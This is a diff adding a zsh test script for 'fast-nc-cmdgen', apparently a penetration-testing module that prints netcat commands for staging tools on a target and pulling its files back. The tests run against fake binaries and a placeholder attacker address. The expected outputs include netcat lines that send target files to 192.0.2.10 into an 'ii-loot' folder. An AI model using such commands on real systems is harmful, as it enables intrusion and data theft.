@@ -1,0 +1,221 @@
+#!/usr/bin/env zsh
+set -eu
+
+root="${0:A:h:h:h}"
+tmp_dir="$(mktemp -d)"
+trap 'command rm -rf -- "$tmp_dir"' EXIT
+mkdir -p "${tmp_dir}/bin" "${tmp_dir}/www" "${tmp_dir}/state/fast-nc-cmdgen"
+
+print -r -- 'fake-exe-content' >"${tmp_dir}/www/nc64.exe"   # 17 bytes
+print -r -- 'fake-32-bit-content' >"${tmp_dir}/www/nc32.exe"
+
+# Fake python3: port-check mode (-c CODE PORT) honors II_FNC_FREE_PORTS and
+# II_FNC_DENIED_PORTS; anything else exits 0. Absolute shebang so it also runs
+# under the minimal PATH of test 14 (where env cannot find sh).
+print -rl -- \
+  '#!/bin/sh' \
+  'if [ "$1" = "-c" ]; then' \
+  '  port="$3"' \
+  '  case " ${II_FNC_FREE_PORTS:-} " in *" $port "*) exit 0 ;; esac' \
+  '  case " ${II_FNC_DENIED_PORTS:-} " in *" $port "*) exit 3 ;; esac' \
+  '  exit 2' \
+  'fi' \
+  'exit 0' \
+  >"${tmp_dir}/bin/python3"
+chmod +x "${tmp_dir}/bin/python3"
+
+# Fake nc: logs its arguments and exits (the shell performs the redirects).
+print -rl -- \
+  '#!/usr/bin/env sh' \
+  'printf "%s\n" "$*" >>"${II_FNC_NC_LOG:-/dev/null}"' \
+  'exit 0' \
+  >"${tmp_dir}/bin/nc"
+chmod +x "${tmp_dir}/bin/nc"
+
+# Fake fzf: picker mode emits ACTION then the line containing II_TEST_SELECT.
+print -rl -- \
+  '#!/usr/bin/env sh' \
+  'printf "%s\n" "$@" >"$II_FZF_ARGS_LOG"' \
+  'action="${II_TEST_ACTION:-enter}"' \
+  '[ "$action" = "quit" ] && exit 1' \
+  'line="$(awk -v s="${II_TEST_SELECT:-}" "index(\$0, s) { print; exit }")"' \
+  'printf "%s\n%s\n" "$action" "$line"' \
+  >"${tmp_dir}/bin/fzf"
+chmod +x "${tmp_dir}/bin/fzf"
+
+print -rl -- '#!/usr/bin/env sh' 'cat "${II_PICK_LOCATE_RESULTS:-/dev/null}"' \
+  >"${tmp_dir}/bin/locate"
+chmod +x "${tmp_dir}/bin/locate"
+
+export PATH="${tmp_dir}/bin:${PATH}"
+export II_CONFIG_FILE=/dev/null
+export II_COLOR=never
+export NO_COLOR=1
+export II_MODULE_DIR="${root}/src/module"
+export II_PICK_STATE_DIR="${tmp_dir}/state"
+export II_FNC_NC_LOG="${tmp_dir}/nc.log"
+export II_FZF_ARGS_LOG="${tmp_dir}/fzf.args"
+export lhost=192.0.2.10
+source "${root}/src/zsh/ii.plugin.zsh"
+
+# 1. Basic cmd upload: default rdir %TEMP%, first free port 443, byte count hint.
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell cmd \
+  --nc-path nc.exe --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t1.out"
+grep -Fx '[ Windows ]' "${tmp_dir}/t1.out"
+grep -Fx 'nc.exe 192.0.2.10 443 > %TEMP%\nc64.exe' "${tmp_dir}/t1.out"
+grep -Fx 'sending nc64.exe (17 bytes) on 0.0.0.0:443; verify the target file is 17 bytes, then Ctrl-C' "${tmp_dir}/t1.out"
+grep -Fx -- '-l -p 443' "${tmp_dir}/nc.log"
+
+# 2. Port scan walks the non-contiguous list to the first free port (8888).
+II_FNC_FREE_PORTS='8888' ii m fast-nc-cmdgen upload --shell cmd \
+  --nc-path nc.exe --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t2.out"
+grep -Fx 'nc.exe 192.0.2.10 8888 > %TEMP%\nc64.exe' "${tmp_dir}/t2.out"
+grep -Fx -- '-l -p 8888' "${tmp_dir}/nc.log"
+
+# 3. All ports occupied fails with the per-port reason list.
+set +e
+II_FNC_FREE_PORTS='' ii m fast-nc-cmdgen upload --shell cmd \
+  --nc-path nc.exe --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t3.out" 2>"${tmp_dir}/t3.err"
+t3_status=$?
+set -e
+[[ "$t3_status" == 1 ]]
+grep -Fx 'ii: fast-nc-cmdgen: no free port in 443,1234,4444,8000,8888,9000-9004 (443 in use, 1234 in use, 4444 in use, 8000 in use, 8888 in use, 9000 in use, 9001 in use, 9002 in use, 9003 in use, 9004 in use)' "${tmp_dir}/t3.err"
+
+# 4. Explicit lport wins; explicit lport in use fails without fallback.
+II_FNC_FREE_PORTS='9999' ii m fast-nc-cmdgen upload --shell cmd \
+  --nc-path nc.exe --lfile "${tmp_dir}/www/nc64.exe" --lport 9999 >"${tmp_dir}/t4.out"
+grep -Fx 'nc.exe 192.0.2.10 9999 > %TEMP%\nc64.exe' "${tmp_dir}/t4.out"
+set +e
+II_FNC_FREE_PORTS='' ii m fast-nc-cmdgen upload --shell cmd \
+  --nc-path nc.exe --lfile "${tmp_dir}/www/nc64.exe" --lport 443 >"${tmp_dir}/t4b.out" 2>"${tmp_dir}/t4b.err"
+t4b_status=$?
+set -e
+[[ "$t4b_status" == 1 ]]
+grep -Fx 'ii: fast-nc-cmdgen: port 443 is already in use' "${tmp_dir}/t4b.err"
+
+# 5. Powershell upload wraps the nc command in cmd /c (PS > is UTF-16, no <).
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell powershell \
+  --nc-path nc.exe --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t5.out"
+grep -Fx '[ PowerShell ]' "${tmp_dir}/t5.out"
+grep -Fx 'cmd /c "nc.exe 192.0.2.10 443 > $env:temp\nc64.exe"' "${tmp_dir}/t5.out"
+
+# 6. Bash upload uses forward slashes and the plain nc command.
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell bash \
+  --nc-path nc --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t6.out"
+grep -Fx '[ Bash ]' "${tmp_dir}/t6.out"
+grep -Fx 'nc 192.0.2.10 443 > /tmp/nc64.exe' "${tmp_dir}/t6.out"
+
+# 7. Missing lhost fails before any port work.
+unset lhost
+set +e
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell cmd \
+  --nc-path nc.exe --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t7.out" 2>"${tmp_dir}/t7.err"
+t7_status=$?
+set -e
+[[ "$t7_status" == 1 ]]
+grep -Fx 'ii: fast-nc-cmdgen: lhost is not set; use ii s lhost <ip>' "${tmp_dir}/t7.err"
+export lhost=192.0.2.10
+
+# 8. Missing nc_path fails with a hint (status 1).
+set +e
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen upload --shell cmd \
+  --lfile "${tmp_dir}/www/nc64.exe" >"${tmp_dir}/t8.out" 2>"${tmp_dir}/t8.err"
+t8_status=$?
+set -e
+[[ "$t8_status" == 1 ]]
+grep -Fx 'ii: fast-nc-cmdgen: nc_path is required (target nc location); use --nc-path PATH' "${tmp_dir}/t8.err"
+
+# Download tests run from the tmp dir so the default ii-loot landing stays local.
+cd "${tmp_dir}"
+
+# 9. Basic cmd download: target sends via <, lands in $PWD/ii-loot (created).
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
+  --nc-path nc.exe --rfile '%TEMP%\report.exe' >"${tmp_dir}/d1.out"
+grep -Fx 'nc.exe 192.0.2.10 443 < %TEMP%\report.exe' "${tmp_dir}/d1.out"
+grep -Fx "receiving report.exe into ${tmp_dir}/ii-loot/report.exe on 0.0.0.0:443; Ctrl-C when the sender finishes" "${tmp_dir}/d1.out"
+[[ -f "${tmp_dir}/ii-loot/report.exe" ]]
+grep -Fx -- '-l -p 443' "${tmp_dir}/nc.log"
+
+# 10. Download collisions auto-rename with the "(N)" scheme, in order.
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
+  --nc-path nc.exe --rfile '%TEMP%\report.exe' >"${tmp_dir}/d2.out"
+grep -Fx "receiving report.exe into ${tmp_dir}/ii-loot/report (1).exe on 0.0.0.0:443; Ctrl-C when the sender finishes" "${tmp_dir}/d2.out"
+[[ -f "${tmp_dir}/ii-loot/report (1).exe" ]]
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
+  --nc-path nc.exe --rfile '%TEMP%\report.exe' >"${tmp_dir}/d2b.out"
+grep -Fx "receiving report.exe into ${tmp_dir}/ii-loot/report (2).exe on 0.0.0.0:443; Ctrl-C when the sender finishes" "${tmp_dir}/d2b.out"
+[[ -f "${tmp_dir}/ii-loot/report (2).exe" ]]
+
+# 11. Explicit --ldir overrides the ii-loot default landing dir.
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
+  --nc-path nc.exe --rfile '%TEMP%\report.exe' --ldir "${tmp_dir}/nc-loot" >"${tmp_dir}/d3.out"
+grep -Fx "receiving report.exe into ${tmp_dir}/nc-loot/report.exe on 0.0.0.0:443; Ctrl-C when the sender finishes" "${tmp_dir}/d3.out"
+[[ -f "${tmp_dir}/nc-loot/report.exe" ]]
+
+# 12. Powershell download wraps the nc command in cmd /c (PS-style rfile).
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell powershell \
+  --nc-path nc.exe --rfile '$env:temp\report.exe' >"${tmp_dir}/d4.out"
+grep -Fx 'cmd /c "nc.exe 192.0.2.10 443 < $env:temp\report.exe"' "${tmp_dir}/d4.out"
+
+# 13. Download missing rfile fails with a hint (status 1).
+set +e
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
+  --nc-path nc.exe >"${tmp_dir}/d5.out" 2>"${tmp_dir}/d5.err"
+d5_status=$?
+set -e
+[[ "$d5_status" == 1 ]]
+grep -Fx 'ii: fast-nc-cmdgen: rfile is required (target file path); use --rfile PATH' "${tmp_dir}/d5.err"
+
+# 14. Download fails cleanly when nc is absent (python3 still present).
+mkdir -p "${tmp_dir}/bin-nonc"
+cp "${tmp_dir}/bin/python3" "${tmp_dir}/bin-nonc/python3"
+# mkdir is external (coreutils), not a zsh builtin, so the module needs it here.
+for tool in head sed awk find mkdir; do
+  ln -s "$(command -v "$tool")" "${tmp_dir}/bin-nonc/$tool"
+done
+set +e
+(
+  export PATH="${tmp_dir}/bin-nonc"
+  II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell cmd \
+    --nc-path nc.exe --rfile '%TEMP%\report.exe' >"${tmp_dir}/d6.out" 2>"${tmp_dir}/d6.err"
+)
+d6_status=$?
+set -e
+[[ "$d6_status" == 1 ]]
+grep -Fx 'ii: fast-nc-cmdgen: required command not found: nc' "${tmp_dir}/d6.err"
+
+# 15. Picker selects a saved bin entry for lfile (core picker, nc namespace).
+printf 'mybin\t%s/www/nc32.exe\n' "$tmp_dir" >"${tmp_dir}/state/fast-nc-cmdgen/bins.tsv"
+II_FNC_FREE_PORTS='443' II_TEST_SELECT='mybin' \
+  ii m fast-nc-cmdgen upload --shell cmd --nc-path nc.exe --rdir '%TEMP%' \
+  >"${tmp_dir}/t9.out"
+grep -Fx 'nc.exe 192.0.2.10 443 > %TEMP%\nc32.exe' "${tmp_dir}/t9.out"
+
+# 16. No subcommand prints module usage (both directions); unknown options fail with status 2.
+ii m fast-nc-cmdgen >"${tmp_dir}/t10.out"
+grep -Fx 'usage: ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) --nc-path PATH [--lfile P] [--rdir D] [--lport N]' "${tmp_dir}/t10.out"
+grep -Fx '       ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) --nc-path PATH [--rfile P] [--ldir D] [--lport N]' "${tmp_dir}/t10.out"
+set +e
+ii m fast-nc-cmdgen upload --shell cmd --bogus >"${tmp_dir}/t11.out" 2>"${tmp_dir}/t11.err"
+t11_status=$?
+set -e
+[[ "$t11_status" == 2 ]]
+grep -Fx 'ii: fast-nc-cmdgen: unknown upload option: --bogus' "${tmp_dir}/t11.err"
+
+# 17. Both modules coexist in one shell without function collisions.
+ii m fast-http-cmdgen >"${tmp_dir}/c1.out"
+ii m fast-nc-cmdgen >"${tmp_dir}/c2.out"
+(( $+functions[ii_module_fast_http_cmdgen_run] ))
+(( $+functions[ii_module_fast_nc_cmdgen_run] ))
+(( $+functions[ii_fhc_upload] ))
+(( $+functions[ii_fhc_download] ))
+(( $+functions[ii_fnc_upload] ))
+(( $+functions[ii_fnc_download] ))
+(( $+functions[ii_zsh_pick_local_file] ))
+
+# 18. Absolute rfile is used verbatim (no default-dir join, no confirm).
+II_FNC_FREE_PORTS='443' ii m fast-nc-cmdgen download --shell bash \
+  --nc-path nc --rfile /tmp/report.bin >"${tmp_dir}/d7.out"
+grep -Fx 'nc 192.0.2.10 443 < /tmp/report.bin' "${tmp_dir}/d7.out"
+
+print 'fast-nc-cmdgen contract passed'
